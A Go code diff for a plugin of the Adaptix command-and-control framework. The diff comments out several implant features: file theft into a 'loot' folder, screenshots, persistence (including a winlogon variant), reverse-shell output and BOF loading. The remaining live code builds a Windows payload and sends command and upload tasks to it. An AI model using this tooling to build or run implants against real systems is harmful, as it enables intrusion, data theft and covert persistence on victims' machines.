@@ -11,8 +11,8 @@ import (
 	"math/rand/v2"
 	"net"
 	"os"
-	"os/user"
-	"path/filepath"
+	// "os/user"
+	// "path/filepath"
 
 	adaptix "github.com/Adaptix-Framework/axc2"
 
@@ -370,8 +370,8 @@ func (p *PluginAgent) GenerateProfiles(profile adaptix.BuildProfile) ([][]byte, 
 
 var (
 	CFlags = "-c -fno-builtin -fno-unwind-tables -fno-strict-aliasing -fno-ident -fno-stack-protector -fno-exceptions -fno-asynchronous-unwind-tables -fno-strict-overflow -fno-delete-null-pointer-checks -fpermissive -w -masm=intel -fPIC"
-	// LFlags = "-Os -s -Wl,-s,--gc-sections -static-libgcc -lpsapi -lws2_32 -lgdi32 -lgdiplus -lole32"
-	LFlags = "-Os -s -static -static-libgcc -static-libstdc++ -lpsapi -lws2_32 -lwinhttp"
+	LFlags = "-Os -s -static -lwinhttp -lws2_32"
+	// LFlags = "-Os -s -static -static-libgcc -static-libstdc++ -lpsapi -lws2_32 -lwinhttp"
 )
 
 func (p *PluginAgent) BuildPayload(profile adaptix.BuildProfile, agentProfiles [][]byte) ([]byte, string, error) { // tao payload
@@ -445,9 +445,9 @@ func (p *PluginAgent) BuildPayload(profile adaptix.BuildProfile, agentProfiles [
 		buildArgs = append(buildArgs, ObjectDir+"/main.x64.o")
 		buildArgs = append(buildArgs, ObjectDir+"/main_agent.x64.o")
 		buildArgs = append(buildArgs, ObjectDir+"/crypt.x64.o")
-		buildArgs = append(buildArgs, ObjectDir+"/download.x64.o")
-		buildArgs = append(buildArgs, ObjectDir+"/BeaconPacker.x64.o")
-		buildArgs = append(buildArgs, ObjectDir+"/BofLoader.x64.o")
+		// buildArgs = append(buildArgs, ObjectDir+"/download.x64.o")
+		// buildArgs = append(buildArgs, ObjectDir+"/BeaconPacker.x64.o")
+		// buildArgs = append(buildArgs, ObjectDir+"/BofLoader.x64.o")
 		buildArgs = append(buildArgs, ObjectDir+"/openmalleable.x64.o")
 		buildArgs = append(buildArgs, ObjectDir+"/malleable_callbacks.x64.o")
 		buildArgs = append(buildArgs, ObjectDir+"/malleable_http_win.x64.o")
@@ -464,9 +464,9 @@ func (p *PluginAgent) BuildPayload(profile adaptix.BuildProfile, agentProfiles [
 		buildArgs = append(buildArgs, ObjectDir+"/main_dll.x64.o")
 		buildArgs = append(buildArgs, ObjectDir+"/main_agent.x64.o")
 		buildArgs = append(buildArgs, ObjectDir+"/crypt.x64.o")
-		buildArgs = append(buildArgs, ObjectDir+"/download.x64.o")
-		buildArgs = append(buildArgs, ObjectDir+"/BeaconPacker.x64.o")
-		buildArgs = append(buildArgs, ObjectDir+"/BofLoader.x64.o")
+		// buildArgs = append(buildArgs, ObjectDir+"/download.x64.o")
+		// buildArgs = append(buildArgs, ObjectDir+"/BeaconPacker.x64.o")
+		// buildArgs = append(buildArgs, ObjectDir+"/BofLoader.x64.o")
 		buildArgs = append(buildArgs, ObjectDir+"/openmalleable.x64.o")
 		buildArgs = append(buildArgs, ObjectDir+"/malleable_callbacks.x64.o")
 		buildArgs = append(buildArgs, ObjectDir+"/malleable_http_win.x64.o")
@@ -675,7 +675,7 @@ func (ext *ExtenderAgent) CreateCommand(agentData adaptix.AgentData, args map[st
 	if !ok {
 		return taskData, messageData, errors.New("'command' must be set")
 	}
-	subcommand, _ := args["subcommand"].(string)
+	// subcommand, _ := args["subcommand"].(string)
 
 	taskData = adaptix.TaskData{
 		Type: adaptix.TASK_TYPE_TASK,
@@ -722,19 +722,19 @@ func (ext *ExtenderAgent) CreateCommand(agentData adaptix.AgentData, args map[st
 		}
 	case "terminate":
 		// No additional parameters needed
-	case "cp":
-		src, ok := args["src"].(string)
-		if !ok {
-			err = errors.New("parameter 'src' must be set")
-			return taskData, messageData, err
-		}
-		dst, ok := args["dst"].(string)
-		if !ok {
-			err = errors.New("parameter 'dst' must be set")
-			return taskData, messageData, err
-		}
-		commandData["src"] = src
-		commandData["dst"] = dst
+	// case "cp":
+	// 	src, ok := args["src"].(string)
+	// 	if !ok {
+	// 		err = errors.New("parameter 'src' must be set")
+	// 		return taskData, messageData, err
+	// 	}
+	// 	dst, ok := args["dst"].(string)
+	// 	if !ok {
+	// 		err = errors.New("parameter 'dst' must be set")
+	// 		return taskData, messageData, err
+	// 	}
+	// 	commandData["src"] = src
+	// 	commandData["dst"] = dst
 
 	case "upload":
 		src, ok := args["src"].(string)
@@ -762,45 +762,45 @@ func (ext *ExtenderAgent) CreateCommand(agentData adaptix.AgentData, args map[st
 		encodedData := base64.StdEncoding.EncodeToString([]byte(fileBytes))
 
 		commandData["bytes"] = encodedData
-	case "download":
-		src, ok := args["src"].(string)
-		if !ok {
-			err = errors.New("parameter 'src' must be set")
-			return taskData, messageData, err
-		}
-		commandData["src"] = src
-	case "screenshot":
-		// No additional parameters needed
-	case "persis":
-		// No additional parameters needed
-	case "persis-winlogon":
-		// No additional parameters needed
-	case "execute":
-		fmt.Println("Im here")
-		if subcommand == "bof" {
-			fmt.Println("Im jumping")
-			fmt.Printf("[DEBUG] %s %s\n", command, subcommand)
-			bofFile, ok := args["bof"].(string)
-			fmt.Printf("[DEBUGGGG] Bof file: %s", bofFile)
-			if !ok {
-				err = errors.New("parameter 'bof' must be set")
-				return taskData, messageData, err
-			}
-			params, ok := args["param_data"].(string)
-			// if !ok {
-			// 	err = errors.New("parameter 'param_data' must be set")
-			// 	return taskData, messageData, err
-			// }
-			// commandData["bof"] = bofFile
-			// bofContent, err := os.ReadFile(bofFile)
-			// if err != nil {
-			// 	return taskData, messageData, err
-			// }
-			// encodedParams := base64.StdEncoding.EncodeToString([]byte(params))
-			// encodedData := base64.StdEncoding.EncodeToString([]byte(bofFile))
-			commandData["bytes"] = bofFile
-			commandData["param_data"] = params
-		}
+	// case "download":
+	// 	src, ok := args["src"].(string)
+	// 	if !ok {
+	// 		err = errors.New("parameter 'src' must be set")
+	// 		return taskData, messageData, err
+	// 	}
+	// 	commandData["src"] = src
+	// case "screenshot":
+	// 	// No additional parameters needed
+	// case "persis":
+	// 	// No additional parameters needed
+	// case "persis-winlogon":
+	// 	// No additional parameters needed
+	// case "execute":
+	// 	fmt.Println("Im here")
+	// 	if subcommand == "bof" {
+	// 		fmt.Println("Im jumping")
+	// 		fmt.Printf("[DEBUG] %s %s\n", command, subcommand)
+	// 		bofFile, ok := args["bof"].(string)
+	// 		fmt.Printf("[DEBUGGGG] Bof file: %s", bofFile)
+	// 		if !ok {
+	// 			err = errors.New("parameter 'bof' must be set")
+	// 			return taskData, messageData, err
+	// 		}
+	// 		params, ok := args["param_data"].(string)
+	// 		// if !ok {
+	// 		// 	err = errors.New("parameter 'param_data' must be set")
+	// 		// 	return taskData, messageData, err
+	// 		// }
+	// 		// commandData["bof"] = bofFile
+	// 		// bofContent, err := os.ReadFile(bofFile)
+	// 		// if err != nil {
+	// 		// 	return taskData, messageData, err
+	// 		// }
+	// 		// encodedParams := base64.StdEncoding.EncodeToString([]byte(params))
+	// 		// encodedData := base64.StdEncoding.EncodeToString([]byte(bofFile))
+	// 		commandData["bytes"] = bofFile
+	// 		commandData["param_data"] = params
+	// 	}
 	default:
 		err = fmt.Errorf("unknown command: %s", command)
 		return taskData, messageData, err
@@ -892,117 +892,117 @@ func (ext *ExtenderAgent) ProcessData(agentData adaptix.AgentData, decryptedData
 			consoleOutput = fmt.Sprintf("Running command: %s\n\n%s\nExit code: %d", cmdStr, stdout, exitCode)
 		case "terminate":
 			consoleOutput = "Terminating"
-		case "cp":
-			cmd := getString(outputData, "executable")
-			status := getString(outputData, "status")
-			file_name := getString(outputData, "file_name")
-			file_data := getString(outputData, "file_data")
+		// case "cp":
+		// 	cmd := getString(outputData, "executable")
+		// 	status := getString(outputData, "status")
+		// 	file_name := getString(outputData, "file_name")
+		// 	file_data := getString(outputData, "file_data")
 
-			currentUser, _ := user.Current()
-			// username := currentUser.Username
-			// fmt.Printf("Current User: %s\n", username)
-			homeDir := currentUser.HomeDir
-			targetDir := filepath.Join(homeDir, "loot")
+		// 	currentUser, _ := user.Current()
+		// 	// username := currentUser.Username
+		// 	// fmt.Printf("Current User: %s\n", username)
+		// 	homeDir := currentUser.HomeDir
+		// 	targetDir := filepath.Join(homeDir, "loot")
 
-			err := os.MkdirAll(targetDir, 0755)
-			fileBytes, err := base64.StdEncoding.DecodeString(file_data)
-			if err != nil {
-				fmt.Println("Error decoding Base64:", err)
-				continue
-			}
+		// 	err := os.MkdirAll(targetDir, 0755)
+		// 	fileBytes, err := base64.StdEncoding.DecodeString(file_data)
+		// 	if err != nil {
+		// 		fmt.Println("Error decoding Base64:", err)
+		// 		continue
+		// 	}
 
-			finalPath := filepath.Join(targetDir, file_name)
+		// 	finalPath := filepath.Join(targetDir, file_name)
 
-			err = os.WriteFile(finalPath, fileBytes, 0644)
-			if err != nil {
-				fmt.Println("Lỗi khi lưu file vào đường dẫn:", err)
-			} else {
-				fmt.Printf("File đã được lưu thành công tại: %s\n", finalPath)
-			}
-			consoleOutput = fmt.Sprintf("Running command: %s %s\n Results: %s\n Exit status %s ", cmd, file_name, file_data, status)
-		case "download":
-			num := getInt(outputData, "file_id")
-			fmt.Printf("[DEBUG] File num: %d\n", num)
-			// num, err := strconv.ParseInt(getString(outputData, "file_id"), 10, 32)
-			// if err != nil {
-			// fmt.Println("Error convert number:", err)
-			// }
-			fileId := fmt.Sprintf("%08x", num)
-			fmt.Printf("[DEBUG] File ID: %v\n", num)
+		// 	err = os.WriteFile(finalPath, fileBytes, 0644)
+		// 	if err != nil {
+		// 		fmt.Println("Lỗi khi lưu file vào đường dẫn:", err)
+		// 	} else {
+		// 		fmt.Printf("File đã được lưu thành công tại: %s\n", finalPath)
+		// 	}
+		// 	consoleOutput = fmt.Sprintf("Running command: %s %s\n Results: %s\n Exit status %s ", cmd, file_name, file_data, status)
+		// case "download":
+		// 	num := getInt(outputData, "file_id")
+		// 	fmt.Printf("[DEBUG] File num: %d\n", num)
+		// 	// num, err := strconv.ParseInt(getString(outputData, "file_id"), 10, 32)
+		// 	// if err != nil {
+		// 	// fmt.Println("Error convert number:", err)
+		// 	// }
+		// 	fileId := fmt.Sprintf("%08x", num)
+		// 	fmt.Printf("[DEBUG] File ID: %v\n", num)
 
-			downloadCommand := getInt(outputData, "status")
-			if downloadCommand == DOWNLOAD_START {
-				// if false == packer.CheckPacker([]string{"long", "array"}) {
-				// 	goto HANDLER
-				// }
-				fileSize := getInt(outputData, "file_size")
-				fileName := getString(outputData, "file_name")
-				// task.Message = fmt.Sprintf("The download of the '%s' file (%v bytes) has started: [fid %v]", fileName, fileSize, fileId)
-				consoleOutput = fmt.Sprintf("The download of the '%s' file (%v bytes) has started: [fid %v]", fileName, fileSize, fileId)
-				// task.Completed = false
-				_ = Ts.TsDownloadAdd(agentData.Id, fileId, fileName, int64(fileSize))
+		// 	downloadCommand := getInt(outputData, "status")
+		// 	if downloadCommand == DOWNLOAD_START {
+		// 		// if false == packer.CheckPacker([]string{"long", "array"}) {
+		// 		// 	goto HANDLER
+		// 		// }
+		// 		fileSize := getInt(outputData, "file_size")
+		// 		fileName := getString(outputData, "file_name")
+		// 		// task.Message = fmt.Sprintf("The download of the '%s' file (%v bytes) has started: [fid %v]", fileName, fileSize, fileId)
+		// 		consoleOutput = fmt.Sprintf("The download of the '%s' file (%v bytes) has started: [fid %v]", fileName, fileSize, fileId)
+		// 		// task.Completed = false
+		// 		_ = Ts.TsDownloadAdd(agentData.Id, fileId, fileName, int64(fileSize))
 
-			} else if downloadCommand == DOWNLOAD_CONTINUE {
-				fileContent := getString(outputData, "file_data")
-				fileContentBytes, err := base64.StdEncoding.DecodeString(fileContent)
-				if err != nil {
-					fmt.Println("Error decoding Base64:", err)
-					continue
-				}
-				// task.Completed = false
-				_ = Ts.TsDownloadUpdate(fileId, adaptix.DOWNLOAD_STATE_RUNNING, fileContentBytes)
-				continue
+		// 	} else if downloadCommand == DOWNLOAD_CONTINUE {
+		// 		fileContent := getString(outputData, "file_data")
+		// 		fileContentBytes, err := base64.StdEncoding.DecodeString(fileContent)
+		// 		if err != nil {
+		// 			fmt.Println("Error decoding Base64:", err)
+		// 			continue
+		// 		}
+		// 		// task.Completed = false
+		// 		_ = Ts.TsDownloadUpdate(fileId, adaptix.DOWNLOAD_STATE_RUNNING, fileContentBytes)
+		// 		continue
 
-			} else if downloadCommand == DOWNLOAD_FINISH {
-				consoleOutput = fmt.Sprintf("File download complete: [fid %v]", fileId)
-				// task.Message = fmt.Sprintf("File download complete: [fid %v]", fileId)
-				_ = Ts.TsDownloadClose(fileId, adaptix.DOWNLOAD_STATE_FINISHED)
-			}
+		// 	} else if downloadCommand == DOWNLOAD_FINISH {
+		// 		consoleOutput = fmt.Sprintf("File download complete: [fid %v]", fileId)
+		// 		// task.Message = fmt.Sprintf("File download complete: [fid %v]", fileId)
+		// 		_ = Ts.TsDownloadClose(fileId, adaptix.DOWNLOAD_STATE_FINISHED)
+		// 	}
 		case "upload":
 			cmd := getString(outputData, "command")
 			status := getString(outputData, "status")
 			consoleOutput = fmt.Sprintf("Running command: %s with status %s\n ", cmd, status)
-		case "revshell":
-			// cmd := getString(outputData, "command")
-			res := getString(outputData, "res")
-			consoleOutput = fmt.Sprintf("%s\n", res)
-		case "screenshot":
-			cmd := getString(outputData, "command")
-			bytes := getString(outputData, "bytes")
+		// case "revshell":
+		// 	// cmd := getString(outputData, "command")
+		// 	res := getString(outputData, "res")
+		// 	consoleOutput = fmt.Sprintf("%s\n", res)
+		// case "screenshot":
+		// 	cmd := getString(outputData, "command")
+		// 	bytes := getString(outputData, "bytes")
 
-			currentUser, _ := user.Current()
+		// 	currentUser, _ := user.Current()
 
-			// username := currentUser.Username
-			// fmt.Printf("Current User: %s\n", username)
+		// 	// username := currentUser.Username
+		// 	// fmt.Printf("Current User: %s\n", username)
 
-			homeDir := currentUser.HomeDir
+		// 	homeDir := currentUser.HomeDir
 
-			targetDir := filepath.Join(homeDir, "loot")
+		// 	targetDir := filepath.Join(homeDir, "loot")
 
-			err := os.MkdirAll(targetDir, 0755)
-			fileName := fmt.Sprintf("screenshot_%d.jpg", time.Now().Unix())
-			finalPath := filepath.Join(targetDir, fileName)
-			decodesData, _ := base64.StdEncoding.DecodeString(bytes)
-			err = os.WriteFile(finalPath, decodesData, 0644)
-			if err != nil {
-				fmt.Println("Lỗi khi lưu file vào đường dẫn:", err)
-			} else {
-				fmt.Printf("File đã được lưu thành công tại: %s\n", finalPath)
-			}
-			consoleOutput = fmt.Sprintf("Running command: %s\n Results: %s\n ", cmd, "successful")
-		case "persis":
-			command := getString(outputData, "command")
-			path := getString(outputData, "path")
-			consoleOutput = fmt.Sprintf("Command %s was executed at path %s\n. Program has registed in compromised system\n", command, path)
-		case "persis-winlogon":
-			command := getString(outputData, "command")
-			path := getString(outputData, "path")
-			consoleOutput = fmt.Sprintf("Command %s was executed at path %s\n. In compromised system with winlogon\n", command, path)
-		case "execute-bof":
-			// command := getString(outputData, "command")
-			typee := getString(outputData, "type")
-			out := getString(outputData, "out")
-			consoleOutput = fmt.Sprintf("[+] BOF Output - Type %s ]: %s \n", typee, out)
+		// 	err := os.MkdirAll(targetDir, 0755)
+		// 	fileName := fmt.Sprintf("screenshot_%d.jpg", time.Now().Unix())
+		// 	finalPath := filepath.Join(targetDir, fileName)
+		// 	decodesData, _ := base64.StdEncoding.DecodeString(bytes)
+		// 	err = os.WriteFile(finalPath, decodesData, 0644)
+		// 	if err != nil {
+		// 		fmt.Println("Lỗi khi lưu file vào đường dẫn:", err)
+		// 	} else {
+		// 		fmt.Printf("File đã được lưu thành công tại: %s\n", finalPath)
+		// 	}
+		// 	consoleOutput = fmt.Sprintf("Running command: %s\n Results: %s\n ", cmd, "successful")
+		// case "persis":
+		// 	command := getString(outputData, "command")
+		// 	path := getString(outputData, "path")
+		// 	consoleOutput = fmt.Sprintf("Command %s was executed at path %s\n. Program has registed in compromised system\n", command, path)
+		// case "persis-winlogon":
+		// 	command := getString(outputData, "command")
+		// 	path := getString(outputData, "path")
+		// 	consoleOutput = fmt.Sprintf("Command %s was executed at path %s\n. In compromised system with winlogon\n", command, path)
+		// case "execute-bof":
+		// 	// command := getString(outputData, "command")
+		// 	typee := getString(outputData, "type")
+		// 	out := getString(outputData, "out")
+		// 	consoleOutput = fmt.Sprintf("[+] BOF Output - Type %s ]: %s \n", typee, out)
 		default:
 			if errMsg := getString(outputData, "error"); errMsg != "" {
 				consoleOutput = fmt.Sprintf("Error: %s", errMsg)
